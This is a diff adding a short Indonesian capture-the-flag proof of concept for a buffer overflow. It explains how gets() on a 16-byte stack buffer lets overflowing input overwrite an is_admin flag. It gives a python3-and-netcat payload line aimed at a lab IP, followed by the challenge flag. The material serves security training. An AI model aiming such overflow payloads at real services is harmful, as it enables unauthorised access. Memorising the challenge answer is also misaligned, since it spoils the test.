@@ -1,0 +1,12 @@
+=== POC PWN-01 : Buffer Overflow (Overwrite Variabel is_admin) ===
+
+Di stack, buffer char buf[16] berada tepat sebelum int is_admin = 0. Karena
+input tidak dibatasi (gets), mengirim lebih dari 16 byte akan meluap (overflow)
+dan menimpa nilai is_admin menjadi non-zero sehingga akses admin terbuka.
+
+>>> PAYLOAD / COMMAND <<<
+# Pilih menu 1 di nc <IP> 8086, lalu kirim >= 17 karakter:
+python3 -c "print('1\n' + 'A'*20 + '\n0')" | nc 192.168.56.1 8086
+
+>>> FLAG <<<
+LKS{bof_overwrite_variabel_admin}
